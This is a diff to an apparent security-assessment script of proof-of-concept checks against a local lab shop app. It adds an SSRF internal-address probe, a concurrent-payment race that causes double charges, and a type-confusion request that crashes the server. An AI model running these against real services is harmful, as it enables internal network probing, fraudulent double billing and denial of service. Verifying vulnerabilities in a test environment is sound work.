@@ -95,6 +95,7 @@ EOF
 node "$TMP/up.mjs"
 
 echo "### PoC-13 Information disclosure nei messaggi d'errore (oracolo SSRF)"
+login M2 mario@shoplab.local 'User123!'
 for u in http://127.0.0.1:3000/ http://10.0.0.1/ http://nonexistent.invalid/; do
   curl -s -b "$TMP/M2" -c "$TMP/M2" -o /dev/null -F "bio=x" -F "avatar_url=$u" "$B/profile"
   printf "   %-28s -> " "$u"; curl -s -b "$TMP/M2" -c "$TMP/M2" "$B/profile" | grep -o 'notice">[^<]*' | sed 's/notice">//'
@@ -106,5 +107,24 @@ echo "   host 7f000001.08080808.rbndr.us alterna 127.0.0.1 / 8.8.8.8: vedi anali
 echo "### PoC-15 Rate limiting assente su /forgot-password (spam di token)"
 for i in $(seq 20); do curl -s -o /dev/null -w "%{http_code} " -d "email=mario@shoplab.local" "$B/forgot-password"; done; echo
 echo "   token generati nel log: $(grep -c 'reset-password?token=' "$LOG")"
+
+echo "### PoC-16 Race condition sul pagamento: 10 richieste concorrenti sullo stesso ordine"
+cat > "$TMP/race.mjs" <<'EOF'
+const B='http://localhost:3000';
+const l=await fetch(B+'/login',{method:'POST',headers:{'content-type':'application/x-www-form-urlencoded'},body:'email=mario@shoplab.local&password=User123!',redirect:'manual'});
+const cookie=l.headers.get('set-cookie').split(';')[0];
+const o=await fetch(B+'/orders',{method:'POST',headers:{cookie,'content-type':'application/x-www-form-urlencoded'},body:'product_id=1&quantity=1',redirect:'manual'});
+const id=o.headers.get('location').split('/').pop();
+await Promise.all(Array.from({length:10},()=>fetch(B+`/orders/${id}/pay`,{method:'POST',headers:{cookie},redirect:'manual'})));
+console.log('   ordine #'+id+': 10 richieste di pagamento inviate in parallelo');
+EOF
+BEFORE=$(grep -c "Disponibilità o stato ordine modificati" "$LOG")
+node "$TMP/race.mjs"; sleep 1
+AFTER=$(grep -c "Disponibilità o stato ordine modificati" "$LOG")
+echo "   addebiti eseguiti presso il provider ma scartati dalla transazione: $((AFTER-BEFORE)) (doppio addebito)"
+
+echo "### PoC-17 DoS: type confusion su /register (username[a]=1)"
+curl -s -m 3 -o /dev/null -d "username[a]=1&email=x@y.it&password=Password1" "$B/register"
+sleep 0.5; up && echo "   server VIVO" || echo "   server CRASHATO"; ensure
 
 powershell -NoProfile -Command "Get-CimInstance Win32_Process -Filter \"Name='node.exe'\" | Where-Object { \$_.CommandLine -like '*app.js*' } | ForEach-Object { Stop-Process -Id \$_.ProcessId -Force }" 2>/dev/null || pkill -f "node app.js" 2>/dev/null || true
